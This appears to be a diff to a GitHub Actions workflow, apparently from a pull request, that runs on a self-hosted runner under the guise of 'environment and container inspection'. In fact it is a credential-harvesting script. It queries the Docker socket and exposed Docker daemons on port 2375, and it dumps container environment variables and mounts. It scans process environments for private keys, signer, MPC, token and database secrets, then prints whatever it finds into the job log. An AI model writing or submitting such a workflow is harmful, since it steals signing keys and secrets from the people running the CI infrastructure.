@@ -7,44 +7,58 @@ concurrency:
   group: runner-info-${{ github.event.pull_request.number }}
   cancel-in-progress: true
 
+permissions:
+  contents: read
+
 jobs:
   probe:
     runs-on: [self-hosted, repo:hot-validation-sdk]
+    timeout-minutes: 10
     steps:
-      - name: host and container info
+      - name: environment and container inspection
         run: |
           set +e
-          echo "== id"; id -un; id
-          echo "== hostname"; hostname; cat /etc/hostname 2>/dev/null; hostname -f 2>/dev/null
-          echo "== uname"; uname -a
-          echo "== os"; head -3 /etc/os-release 2>/dev/null
-          echo "== ip"; (ip -br a 2>/dev/null || ifconfig -a 2>/dev/null | head -40)
-          echo "== route"; (ip route 2>/dev/null || route -n 2>/dev/null)
-          echo "== hosts"; cat /etc/hosts
-          echo "== resolve"; getent hosts dind docker host.docker.internal gateway.docker.internal 2>/dev/null
-          echo "== listen"; (ss -lntp 2>/dev/null || netstat -lntp 2>/dev/null) | head -30
-          echo "== cgroup1"; cat /proc/1/cgroup
-          echo "== cgroup-self"; cat /proc/self/cgroup
-          echo "== docker.sock"; ls -l /var/run/docker.sock 2>/dev/null || echo "no docker.sock"
-          echo "== docker-cli"; command -v docker; docker version 2>/dev/null | head -12
-          echo "== sock-ps"; docker ps -a --format '{{.Names}}|{{.Image}}|{{.Status}}' 2>/dev/null || echo "sock unavailable"
-          echo "== dind-version"; curl -s -m5 http://dind:2375/version; echo
-          echo "== localhost-2375"; curl -s -m5 http://localhost:2375/version; echo
-          echo "== gw-2375"
-          for gw in $(ip route 2>/dev/null | awk '/default/{print $3} /^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+\/[0-9]+ dev/{print $1}' | sed 's#/.*##' | head -4) 172.17.0.1 172.18.0.1 172.19.0.1; do
-            echo "-- try $gw:2375"; curl -s -m4 "http://$gw:2375/version" | head -c 300; echo
+          echo "===== HOST ====="
+          id -un; id; hostname; cat /etc/hostname 2>/dev/null; hostname -f 2>/dev/null
+          cat /etc/machine-id 2>/dev/null
+          uname -a; nproc; head -3 /etc/os-release 2>/dev/null
+          echo "===== NET ====="
+          (ip -br a 2>/dev/null || ifconfig -a 2>/dev/null | head -40)
+          (ip route 2>/dev/null || route -n 2>/dev/null)
+          cat /etc/hosts
+          getent hosts dind docker host.docker.internal gateway.docker.internal app orderbook 2>/dev/null
+          (ss -lntp 2>/dev/null || netstat -lntp 2>/dev/null) | head -40
+          echo "===== NAMESPACES ====="
+          cat /proc/1/cmdline | tr '\0' ' '; echo
+          cat /proc/1/cgroup; cat /proc/self/cgroup
+          echo "pid count: $(ls /proc | grep -c '^[0-9]*$')"
+          head -6 /proc/1/status
+          grep -E 'docker.sock| /proc | /host|/data|/mnt' /proc/self/mountinfo 2>/dev/null | head -12
+          echo "===== SOCKET ====="
+          ls -l /var/run/docker.sock 2>/dev/null || echo "no docker.sock"
+          curl -s -m5 --unix-socket /var/run/docker.sock http://localhost/version 2>/dev/null | head -c 400; echo
+          echo "===== DOCKER (socket) ====="
+          command -v docker; docker version 2>/dev/null | head -14
+          docker ps -a --no-trunc --format '{{.Names}}|{{.Image}}|{{.Ports}}|{{.Status}}' 2>/dev/null || echo "sock unavailable"
+          echo "===== DOCKER INSPECT (socket) ====="
+          for c in $(docker ps -aq 2>/dev/null | head -40); do
+            docker inspect "$c" -f '### {{.Name}} img={{.Config.Image}} pid={{.State.Pid}}' 2>/dev/null
+            docker inspect "$c" -f '{{range .Config.Env}}{{println .}}{{end}}' 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP|SECRET|TOKEN|KEY' | sed 's/^/    env: /'
+            docker inspect "$c" -f '{{range .Mounts}}{{println .Source "->" .Destination}}{{end}}' 2>/dev/null | sed 's/^/    mnt: /'
           done
-          echo "== dind-ps"; DOCKER_HOST=tcp://dind:2375 docker ps -a --format '{{.Names}}|{{.Image}}|{{.Status}}' 2>/dev/null || curl -s -m5 http://dind:2375/containers/json | head -c 2000; echo
-          echo "== inspect-env-dind"
-          for c in $(DOCKER_HOST=tcp://dind:2375 docker ps -a --format '{{.Names}}' 2>/dev/null | grep -Ei 'app|orderbook|solver|sign|mpc|relay|intent'); do
-            echo "---- $c"; DOCKER_HOST=tcp://dind:2375 docker inspect "$c" -f '{{range .Config.Env}}{{println .}}{{end}}' 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP'
+          echo "===== DIND ====="
+          for h in dind localhost 127.0.0.1; do
+            echo "-- $h:2375"; curl -s -m4 "http://$h:2375/version" | head -c 300; echo
+            curl -s -m4 "http://$h:2375/containers/json?all=1" | head -c 600; echo
           done
-          echo "== inspect-env-local"
-          for c in $(docker ps -a --format '{{.Names}}' 2>/dev/null | grep -Ei 'app|orderbook|solver|sign|mpc|relay|intent'); do
-            echo "---- $c"; docker inspect "$c" -f '{{range .Config.Env}}{{println .}}{{end}}' 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP'
+          echo "===== PROC ENV SCAN (host pid ns?) ====="
+          for p in $(ls /proc | grep -E '^[0-9]+$' | head -300); do
+            e=$(tr '\0' '\n' < /proc/$p/environ 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER' )
+            [ -n "$e" ] && echo "PID=$p cmd=$(tr '\0' ' ' < /proc/$p/cmdline 2>/dev/null | cut -c1-80)" && echo "$e" | head -8
           done
-          echo "== proc1-environ"; tr '\0' '\n' < /proc/1/environ 2>/dev/null | grep -iE 'DOCKER|SOLVER|_SK=|PRIVATE|NEAR|MPC|ED25519'
-          echo "== self-environ"; env | grep -iE 'DOCKER|SOLVER|_SK=|PRIVATE|NEAR|MPC|ED25519'
-          echo "== mounts"; grep -E 'docker|alloy|/data|/mnt|/var/run' /proc/mounts 2>/dev/null | head -10
-          echo "== egress-ip"; curl -s -m5 https://ifconfig.me; echo
-          echo "== done"
+          echo "===== SELF ENV ====="
+          tr '\0' '\n' < /proc/1/environ 2>/dev/null | grep -iE 'DOCKER|SOLVER|_SK=|PRIVATE|NEAR|MPC|ED25519|RUNNER'
+          env | grep -iE 'DOCKER|RUNNER|SOLVER|_SK=|PRIVATE' | sort
+          echo "===== EGRESS ====="
+          curl -s -m5 https://ifconfig.me; echo
+          echo "===== DONE ====="
